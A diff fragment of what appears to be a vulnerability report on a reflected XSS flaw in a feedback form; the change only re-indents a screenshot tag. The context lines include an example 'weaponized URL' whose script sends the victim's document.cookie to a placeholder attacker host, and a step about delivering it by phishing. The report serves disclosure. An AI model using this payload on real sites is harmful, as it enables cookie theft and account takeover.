@@ -34,7 +34,7 @@ An unauthenticated Reflected Cross-Site Scripting (`XSS`) vulnerability exists i
   - Note: `alert(), confirm(), prompt(), console.log(), console.error(), fetch()` all generate valid responses.
      - Here it can be seen that the injected payload executes seamlessly.
     <img width="960" height="540" alt="SCR-20261129-bced" src="https://github.com/user-attachments/assets/83b0ba1b-cb44-4be2-a112-a967177cd597" />
-   <img width="960" height="540" alt="SCR-20261129-bcer" src="https://github.com/user-attachments/assets/291d1a1b-b212-4705-86a8-349f5f5eacb0" />
+     <img width="960" height="540" alt="SCR-20261129-bcer" src="https://github.com/user-attachments/assets/291d1a1b-b212-4705-86a8-349f5f5eacb0" />
 4. Craft a weaponized URL (e.g., `https://feedback.pwnedbox.site/?fname=&lname=<script>fetch('https://attacker.tld/steal?c='+document.cookie)</script>`) and deliver it to a victim via phishing, malicious link, or social engineering; upon opening the link, the payload executes in the victim's browser origin without any user interaction beyond clicking the link.
 
 ## Impact / Risk
